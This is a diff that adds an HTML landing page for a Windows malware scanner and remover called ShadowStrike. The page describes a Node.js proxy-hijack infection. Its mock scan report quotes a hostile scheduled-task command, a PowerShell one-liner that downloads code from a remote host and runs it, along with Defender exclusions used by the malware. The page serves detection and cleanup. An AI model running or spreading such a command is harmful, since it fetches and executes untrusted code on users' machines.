@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ShadowStrike by Synapse — Proxy Hijack Removal</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Exo+2:wght@300;400;600;700&family=JetBrains+Mono:wght@400;500&display=swap');
+  :root{--bg:#05080f;--navy:#070d1a;--surface:#0b1221;--border:rgba(56,182,255,0.12);--border-bright:rgba(56,182,255,0.35);--cyan:#38b6ff;--cyan-dim:rgba(56,182,255,0.12);--cyan-glow:rgba(56,182,255,0.06);--text:#e8f4ff;--muted:#7aaccc;--dim:rgba(120,160,200,0.22)}
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:var(--bg);color:var(--text);font-family:'Exo 2',sans-serif;font-weight:300;line-height:1.7;min-height:100vh;overflow-x:hidden}
+  .grid-bg{position:fixed;inset:0;background-image:linear-gradient(rgba(56,182,255,0.025) 1px,transparent 1px),linear-gradient(90deg,rgba(56,182,255,0.025) 1px,transparent 1px);background-size:44px 44px;pointer-events:none;z-index:0}
+  .glow-orb{position:fixed;width:700px;height:700px;border-radius:50%;background:radial-gradient(circle,rgba(56,182,255,0.05) 0%,transparent 70%);top:-300px;left:50%;transform:translateX(-50%);pointer-events:none;z-index:0}
+  nav{position:fixed;top:0;width:100%;padding:1.25rem 3rem;display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid var(--border);background:rgba(5,8,15,0.88);backdrop-filter:blur(20px);z-index:100}
+  .logo{font-size:1.05rem;font-weight:600;letter-spacing:0.04em;display:flex;align-items:center}
+  .logo a{color:#6ba8cc;font-weight:300;text-decoration:none;transition:color 0.2s}
+  .logo a:hover{color:var(--cyan)}
+  .logo .sep{color:rgba(100,160,200,0.3);margin:0 0.45rem}
+  .logo .product{color:var(--cyan);font-weight:600}
+  .nav-pill{font-family:'JetBrains Mono',monospace;font-size:0.65rem;color:var(--cyan);border:1px solid var(--border-bright);padding:0.3rem 0.85rem;border-radius:100px;background:var(--cyan-dim);letter-spacing:0.1em}
+  main{position:relative;z-index:1}
+  .hero{min-height:100vh;display:flex;flex-direction:column;justify-content:center;align-items:center;text-align:center;padding:8rem 2rem 5rem}
+  .badge{display:inline-flex;align-items:center;gap:0.6rem;font-family:'JetBrains Mono',monospace;font-size:0.63rem;letter-spacing:0.15em;color:var(--cyan);border:1px solid var(--border-bright);padding:0.4rem 1rem;border-radius:100px;margin-bottom:2.5rem;background:var(--cyan-dim);text-transform:uppercase}
+  .badge-dot{width:5px;height:5px;background:var(--cyan);border-radius:50%;box-shadow:0 0 6px var(--cyan);animation:pulse 2s infinite}
+  @keyframes pulse{0%,100%{opacity:1;box-shadow:0 0 6px var(--cyan)}50%{opacity:0.3;box-shadow:0 0 2px var(--cyan)}}
+  h1{font-size:clamp(2.8rem,6vw,5.5rem);font-weight:700;line-height:1.05;letter-spacing:-0.02em;margin-bottom:1.25rem;max-width:800px}
+  h1 .glow{color:var(--cyan);text-shadow:0 0 40px rgba(56,182,255,0.35),0 0 80px rgba(56,182,255,0.12)}
+  .subtitle{font-size:1rem;color:var(--muted);max-width:540px;margin:0 auto 3rem;line-height:1.8;font-weight:300}
+  .cta-row{display:flex;gap:1rem;align-items:center;justify-content:center;flex-wrap:wrap;margin-bottom:1rem}
+  .cta-note{font-family:'JetBrains Mono',monospace;font-size:0.62rem;color:var(--dim);letter-spacing:0.08em}
+  .btn-primary{display:inline-flex;align-items:center;gap:0.6rem;background:var(--cyan);color:#05080f;font-family:'Exo 2',sans-serif;font-size:0.95rem;font-weight:700;letter-spacing:0.04em;padding:1rem 2.25rem;border:none;cursor:pointer;text-decoration:none;border-radius:8px;transition:all 0.2s;box-shadow:0 0 30px rgba(56,182,255,0.2)}
+  .btn-primary:hover{background:#5dc8ff;box-shadow:0 0 40px rgba(56,182,255,0.35);transform:translateY(-1px)}
+  .terminal{margin:2rem auto 5rem;max-width:780px;padding:0 2rem}
+  .terminal-window{background:var(--navy);border:1px solid var(--border);border-radius:12px;overflow:hidden;box-shadow:0 0 60px rgba(56,182,255,0.05)}
+  .terminal-bar{background:var(--surface);padding:0.8rem 1.25rem;display:flex;align-items:center;gap:0.5rem;border-bottom:1px solid var(--border)}
+  .dot{width:10px;height:10px;border-radius:50%}
+  .dot-r{background:#ff5f57}.dot-y{background:#ffbd2e}.dot-g{background:#28c840}
+  .terminal-label{font-family:'JetBrains Mono',monospace;font-size:0.65rem;color:var(--muted);margin-left:auto;letter-spacing:0.05em}
+  .terminal-body{padding:1.5rem 1.75rem;font-family:'JetBrains Mono',monospace;font-size:0.72rem;line-height:1.95}
+  .t-dim{color:var(--dim)}.t-cyan{color:var(--cyan)}.t-red{color:#ff6b6b}.t-green{color:#4ade80}.t-white{color:var(--text);font-weight:500}.t-muted{color:var(--muted)}
+  .t-remove-btn{display:inline-block;background:var(--cyan);color:#05080f;font-family:'JetBrains Mono',monospace;font-size:0.7rem;font-weight:500;padding:0.4rem 1rem;border-radius:4px;margin-top:0.5rem;letter-spacing:0.05em}
+  .section{max-width:900px;margin:0 auto;padding:4rem 2rem}
+  .section-label{font-family:'JetBrains Mono',monospace;font-size:0.62rem;letter-spacing:0.25em;color:var(--cyan);text-transform:uppercase;margin-bottom:2.5rem;display:flex;align-items:center;gap:1rem}
+  .section-label::after{content:'';flex:1;height:1px;background:var(--border)}
+  .warning-box{background:rgba(255,107,107,0.04);border:1px solid rgba(255,107,107,0.18);border-radius:12px;padding:1.75rem 2rem;margin-bottom:3.5rem;display:flex;gap:1.5rem;align-items:flex-start}
+  .warning-icon{font-size:1.1rem;color:#ff6b6b;flex-shrink:0;margin-top:0.15rem}
+  .warning-box h4{font-size:0.9rem;font-weight:600;color:var(--text);margin-bottom:0.35rem}
+  .warning-box p{font-size:0.82rem;color:var(--muted);line-height:1.7;font-weight:300}
+  .steps{display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:1rem;margin-bottom:1rem}
+  .step{background:var(--surface);border:1px solid var(--border);border-radius:12px;padding:1.75rem;transition:border-color 0.2s}
+  .step:hover{border-color:var(--border-bright)}
+  .step-num{font-family:'JetBrains Mono',monospace;font-size:0.62rem;color:var(--cyan);margin-bottom:1rem;letter-spacing:0.1em}
+  .step h3{font-size:0.95rem;font-weight:600;margin-bottom:0.5rem;color:var(--text)}
+  .step p{font-size:0.8rem;color:var(--muted);line-height:1.65;font-weight:300}
+  .synapse-block{background:var(--surface);border:1px solid var(--border);border-radius:16px;padding:3rem;margin:0 0 4rem;display:grid;grid-template-columns:1fr 2fr;gap:3rem;align-items:center}
+  .synapse-logo{text-align:center}
+  .synapse-logo .brain{font-size:4rem;line-height:1;margin-bottom:0.75rem;filter:drop-shadow(0 0 20px rgba(56,182,255,0.4))}
+  .synapse-logo .name{font-size:1.5rem;font-weight:700;color:var(--cyan);text-shadow:0 0 20px rgba(56,182,255,0.3);letter-spacing:0.05em}
+  .synapse-logo .tagline{font-family:'JetBrains Mono',monospace;font-size:0.6rem;color:var(--dim);letter-spacing:0.2em;text-transform:uppercase;margin-top:0.25rem}
+  .synapse-text h3{font-size:1.1rem;font-weight:600;color:var(--text);margin-bottom:0.75rem}
+  .synapse-text p{font-size:0.875rem;color:var(--muted);line-height:1.75;font-weight:300;margin-bottom:1rem}
+  .synapse-text a{font-family:'JetBrains Mono',monospace;font-size:0.65rem;color:var(--cyan);text-decoration:none;letter-spacing:0.1em;border-bottom:1px solid var(--border-bright);padding-bottom:1px;transition:border-color 0.2s}
+  .synapse-text a:hover{border-color:var(--cyan)}
+  .disclaimer{max-width:900px;margin:0 auto;padding:2rem;border-top:1px solid var(--border)}
+  .disclaimer p{font-family:'JetBrains Mono',monospace;font-size:0.6rem;color:var(--dim);line-height:2;letter-spacing:0.03em}
+  footer{max-width:900px;margin:0 auto;padding:2rem;display:flex;justify-content:space-between;align-items:center;border-top:1px solid var(--border);flex-wrap:wrap;gap:1rem}
+  footer p,footer a{font-family:'JetBrains Mono',monospace;font-size:0.62rem;color:var(--muted);text-decoration:none;letter-spacing:0.04em}
+  footer a:hover{color:var(--cyan)}
+  @media(max-width:640px){.synapse-block{grid-template-columns:1fr}.synapse-logo{display:none}}
+</style>
+</head>
+<body>
+<div class="grid-bg"></div>
+<div class="glow-orb"></div>
+<nav>
+  <div class="logo"><a href="https://iamsynapse.online">Synapse</a><span class="sep">/</span><span class="product">ShadowStrike</span></div>
+  <div class="nav-pill">Windows only</div>
+</nav>
+<main>
+  <section class="hero">
+    <div class="badge"><div class="badge-dot"></div>Active threat · Node.js proxy hijack</div>
+    <h1>Your antivirus<br>can't find it.<br><span class="glow">We can.</span></h1>
+    <p class="subtitle">A new class of Windows malware runs as a hidden local proxy — blocking your security tools, redirecting your browser, and phoning home to remote servers. Defender misses it. Malwarebytes can't load. ShadowStrike finds and removes it.</p>
+    <div class="cta-row">
+      <a href="#" class="btn-primary">↓ Download Free Scanner</a>
+    </div>
+    <p class="cta-note">Free scan · removal unlocked inside the app if needed</p>
+  </section>
+
+  <div class="terminal">
+    <div class="terminal-window">
+      <div class="terminal-bar">
+        <div class="dot dot-r"></div><div class="dot dot-y"></div><div class="dot dot-g"></div>
+        <div class="terminal-label">shadowstrike · scan report</div>
+      </div>
+      <div class="terminal-body">
+        <div class="t-dim">══════════════════════════════════════════════════</div>
+        <div class="t-white">&nbsp;&nbsp;ShadowStrike — Local Proxy Hijack Scanner</div>
+        <div class="t-dim">══════════════════════════════════════════════════</div><br>
+        <div class="t-muted">&nbsp;&nbsp;[1/4] Proxy settings &nbsp;&nbsp;&nbsp;&nbsp;... <span class="t-red">+1</span></div>
+        <div class="t-dim">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;[HIT] ProxyEnable=1 → 127.0.0.1:10595</div><br>
+        <div class="t-muted">&nbsp;&nbsp;[2/4] Process on port &nbsp;&nbsp;&nbsp;... <span class="t-red">+1</span></div>
+        <div class="t-dim">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;[HIT] PID 8456 → System32\OSUpdaterV1-ped0o\node.exe</div><br>
+        <div class="t-muted">&nbsp;&nbsp;[3/4] Scheduled tasks &nbsp;&nbsp;&nbsp;... <span class="t-red">+2</span></div>
+        <div class="t-dim">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;[HIT+2] powershell -Command iex (iwr -useb brimoralab.net)</div><br>
+        <div class="t-muted">&nbsp;&nbsp;[4/4] Defender exclusions ... <span class="t-red">+2</span></div>
+        <div class="t-dim">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;[HIT] Excludes C:\WINDOWS\system32</div>
+        <div class="t-dim">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;[HIT] Excludes powershell.EXE</div><br>
+        <div class="t-dim">──────────────────────────────────────────────────</div>
+        <div class="t-white">&nbsp;&nbsp;VERDICT : <span class="t-red">INFECTED — Multiple indicators of compromise</span></div>
+        <div class="t-dim">&nbsp;&nbsp;Score &nbsp;&nbsp;: 6 &nbsp;(0=CLEAN | 1-2=SUSPICIOUS | 3+=INFECTED)</div>
+        <div class="t-dim">──────────────────────────────────────────────────</div><br>
+        <div class="t-cyan">&nbsp;&nbsp;Report saved → Desktop\shadowstrike_report_20260517.txt</div><br>
+        <div class="t-dim">&nbsp;&nbsp;──────────────────────────────────────────────────</div>
+        <div class="t-white">&nbsp;&nbsp;Your machine is infected. Ready to remove it?</div>
+        <div>&nbsp;&nbsp;<span class="t-remove-btn">[ Remove Now ]</span></div>
+      </div>
+    </div>
+  </div>
+
+  <section class="section">
+    <div class="section-label">Why your scanner missed it</div>
+    <div class="warning-box">
+      <div class="warning-icon">⚠</div>
+      <div>
+        <h4>It disabled Defender on install</h4>
+        <p>The malware excluded itself and PowerShell from Windows Defender — then excluded all of System32. It runs as a legitimate Node.js process, intercepts traffic before Malwarebytes can load, and re-downloads itself from two remote C2 servers every time you kill it. Standard tools can't catch what they can't see.</p>
+      </div>
+    </div>
+    <div class="section-label">How it works</div>
+    <div class="steps">
+      <div class="step"><div class="step-num">01</div><h3>Download</h3><p>One download. No install, no Python, no dependencies. Runs directly on Windows.</p></div>
+      <div class="step"><div class="step-num">02</div><h3>Scan</h3><p>Checks proxy settings, running processes, scheduled tasks, and Defender exclusions in under 10 seconds. Full report to your Desktop.</p></div>
+      <div class="step"><div class="step-num">03</div><h3>Review</h3><p>CLEAN, SUSPICIOUS, or INFECTED — with exact details of every finding. You see everything before deciding anything.</p></div>
+      <div class="step"><div class="step-num">04</div><h3>Remove</h3><p>If infected, one click inside the app. Creates a restore point, reboots into Safe Mode, kills the malware where nothing can block it, returns you clean.</p></div>
+    </div>
+  </section>
+
+  <section class="section">
+    <div class="section-label">About Synapse</div>
+    <div class="synapse-block">
+      <div class="synapse-logo">
+        <div class="brain">🧠</div>
+        <div class="name">Synapse</div>
+        <div class="tagline">is coming.</div>
+      </div>
+      <div class="synapse-text">
+        <h3>Built by Synapse</h3>
+        <p>Synapse is an AI orchestration platform being built for developers and power users who refuse to live inside a single tool. It connects your AI stack — Claude, GPT, and whatever comes next — into a single intelligent workflow layer.</p>
+        <p>ShadowStrike is the first product shipped under the Synapse umbrella. Built in a single day after a real infection. Tested on a real machine. Sold because it works.</p>
+        <a href="https://iamsynapse.online">iamsynapse.online →</a>
+      </div>
+    </div>
+  </section>
+
+  <div class="disclaimer">
+    <p>ShadowStrike is provided as-is for diagnostic and removal purposes. A Windows System Restore point is created automatically before any removal actions are taken. We strongly recommend a full system backup before running the removal tool. The developer accepts no liability for data loss or system damage. Use at your own risk. ShadowStrike is a product of Synapse · iamsynapse.online</p>
+  </div>
+
+  <footer>
+    <p>© 2026 Synapse · iamsynapse.online</p>
+    <a href="mailto:support@iamsynapse.online">support@iamsynapse.online</a>
+  </footer>
+</main>
+</body>
+</html>
